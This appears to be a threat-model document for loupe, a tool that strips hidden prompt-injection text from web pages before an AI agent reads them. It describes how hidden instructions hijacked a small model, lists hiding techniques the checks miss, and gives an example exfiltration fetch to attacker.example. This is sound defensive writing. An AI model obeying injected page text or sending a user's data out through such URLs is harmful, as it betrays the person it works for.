@@ -1,0 +1,79 @@
+# Threat model
+
+loupe stands between an AI agent and the web pages it reads. The attacker it's built against is a page: whoever wrote it, or whoever got text into it through a comment or a review, and wants the agent to do something the person it works for didn't ask. This page says what loupe does about that and what it leaves to you, with the reason for each. A way around one of the defences below is a security bug, except a way of hiding text that the checks miss, which is an ordinary one. [SECURITY.md](../SECURITY.md) says how to report each.
+
+## Who loupe trusts
+
+The person who runs loupe is trusted, and so is every option they start it with. loupe also trusts this machine and the Python packages it runs on. On the Bright Data backend, it trusts Bright Data to return the page it fetched.
+
+The agent is trusted less. Its tool calls come from a model that a page read earlier may already have steered, so `loupe mcp` checks every argument a call gives and lets none of them change what the server was started with. A page, and everything it links to or a site sends back, is trusted with nothing.
+
+## What loupe defends against
+
+### Hidden text reaching the model
+
+This is what loupe is for. Both scans look for text a person can't see that a model would still read: text hidden by CSS or by attributes, comments, labels such as `alt` and `aria-label`, meta tags, text in characters that draw nothing, and the rest [how-it-works.md](how-it-works.md#what-the-markup-scan-checks) lists. `loupe mcp`'s `fetch_page` takes what it finds out of the markdown in strip mode, its default, and block mode withholds a page whose hidden text reads like an instruction. Read raw, the six hidden instructions on the canary pages that reach the markdown hijacked Qwen3 4B in 112 of 120 answers. Through `fetch_page` it obeyed none of them ([hijack-rates.md](hijack-rates.md)).
+
+The rendered checks run in an isolated JavaScript world, so a page's scripts can't patch the browser functions they use and make hidden text look visible.
+
+What loupe writes itself carries none of the page's hidden text. `fetch_page`'s header sits between markers that say it's loupe's note and not part of the page. `scan_page` describes each finding without its text, and reports an element name the page made up as a custom element, since a name can spell out an instruction too. An error gives loupe's own reason for a failed fetch, because a site's error page can say anything. `--quote-hidden-text` turns quoting on, for when a person is the one reading the report.
+
+### A page reaching this machine or its network
+
+An agent can be sent to any URL, by the person or by a page, and a URL can name this machine (`http://127.0.0.1:8080/admin`) or a cloud provider's metadata address. `loupe mcp` fetches public addresses only. It resolves each host, refuses it unless every address is public, and connects to an address that passed, so a name that answers with a public address for the check and a private one a moment later (DNS rebinding) gets nowhere. Redirects and stylesheets are checked the same way. The server ignores proxy settings in its environment, since a proxy would make its own connection.
+
+In a rendered scan, every request Chromium makes for the page goes through a proxy on this machine that applies the same check, and WebRTC is kept from sending UDP around it. `--allow-private-addresses` turns all of this off, for testing or for a network you trust.
+
+The command line and the Python API fetch whatever address they're given, this machine included, since the person who runs them chose it. A program that hands them URLs from a model or a page has to check the address itself.
+
+### Pages and calls that try to use up the machine
+
+A fetch on the local backend gives up after 10 seconds connecting, 30 seconds without data or about 60 seconds in all, follows at most 5 redirects and stops reading at 10 MB, or 2 MB for a stylesheet. The size counts what a compressed page expands to. loupe asks for gzip or deflate only and refuses a body sent any other way: Brotli and zstd decode through libraries loupe doesn't pin, and a stack of codings multiplies how far a small body grows. It needs urllib3 2.6 or later, the first release to decompress a chunk at a time (CVE-2025-66471). On urllib3 2.8, a gzip body that expands to 300 MB is refused once 10 MB of it has arrived.
+
+`loupe mcp` adds limits of its own. It obeys robots.txt and waits out a site's crawl delay up to 30 seconds, fetches one page at a time and cuts the markdown to 60,000 characters. Strip mode stops, and withholds the page, after five rounds of taking text out or 50 million word comparisons, so a page built to make the search slow costs a bounded amount of work.
+
+A URL longer than 8000 characters is refused before any request, wherever it comes in, and the refusal gives its length without repeating it. RFC 9110 asks every site to handle URLs of 8000 octets, so no page anyone links to should need more.
+
+### Input loupe doesn't read
+
+loupe fetches http and https URLs that have a host. It refuses one with a space or a control character in it, which most often means two URLs ran together. It reads a page served as `text/html`, as `application/xhtml+xml` or without a type, and refuses any other type: its checks know how HTML hides text, so a clean verdict on a feed or a PDF would say nothing.
+
+`fetch_page` and `scan_page` take `url` and `render`, and refuse a call that gives any other argument. The MCP SDK would drop it unread, and an agent that asked for the page unstripped would take the answer for a yes. `render` takes a boolean, or one of the spellings pydantic reads as one, such as `"yes"` or `0`, and refuses anything else.
+
+### Text aimed at the person reading the output
+
+Page text in the terminal summary has its control and direction-changing characters shown as escapes, so a page can't send an escape sequence to your terminal or reorder what it shows. `loupe report` escapes all page text into HTML and sets a Content-Security-Policy that allows no scripts. loupe never prints the Bright Data token or the Browser API endpoint, nor writes either to a log or a file, and an error that would include the endpoint shows a placeholder.
+
+## What loupe doesn't defend against
+
+### Instructions people can see
+
+loupe takes out text a reader can't see. An instruction printed on the page is the same for the person and the agent, and telling a real one from an article about instructions takes more than a list of phrases. Through `fetch_page`, Qwen3 4B obeyed the printed canary in 17 of 20 answers. Resisting that is up to the agent and whoever built it.
+
+### Hiding loupe's checks miss
+
+Some ways of hiding text get past both scans: text under a picture, under a fixed or sticky element or under a cover the pointer passes through (`pointer-events: none`), text coloured like an image or a gradient behind it, variation selectors that carry bytes after an emoji, and a web font that draws different letters from the characters a model reads. Without rendering, loupe misses more, such as text a script hides. [mcp.md](mcp.md#what-strip-cant-promise) and [hijack-rates.md](hijack-rates.md#what-loupe-does-not-stop) keep the list. SECURITY.md counts these as bugs in the checks, for the hidden-text issue form.
+
+### A copy loupe didn't fetch
+
+loupe's verdict covers its own copy of the page. If the agent fetches the page some other way, or the site serves another visitor something else, that copy wasn't checked.
+
+### Data an agent sends out in a URL
+
+A page that steers an agent can tell it to fetch `https://attacker.example/?notes=` followed by whatever the agent has read, and `loupe mcp` fetches any public URL it's given. The length cap limits what one call carries, but not how many calls an agent makes. Telling such a call from one the person wanted means knowing what the person asked for, which loupe doesn't. That check belongs to the agent's host, which can limit the sites a tool may reach.
+
+### Chromium running a hostile page
+
+A rendered scan runs the page's scripts in Chromium. Playwright starts Chromium without its sandbox unless told otherwise, and loupe doesn't tell it, so a page that exploited a bug in Chromium would run with your account's rights. Keep Chromium current with `playwright install chromium`. Where that isn't enough, run loupe in a container, or start the server with `loupe mcp --scan markup`, which never starts Chromium and so gives up the rendered checks. A rendered scan through Bright Data's Browser API runs the page on Bright Data's machines.
+
+### Size on the Bright Data backend
+
+Bright Data's answer is read whole before loupe measures it. `loupe mcp` refuses a page over 10 MB only once it holds the page, and the command line sets no limit on that backend.
+
+### Calls that keep coming
+
+`loupe mcp` answers one page at a time but doesn't limit how many calls an agent makes, so an agent caught in a loop keeps fetching until something else stops it. Each site still gets its robots.txt obeyed and its crawl delay waited out.
+
+### Everything outside loupe
+
+A compromised machine, or a poisoned package among loupe's dependencies, can do anything loupe can, and loupe doesn't try to guard against either. Nor does it decide what the model does with the text it's handed.
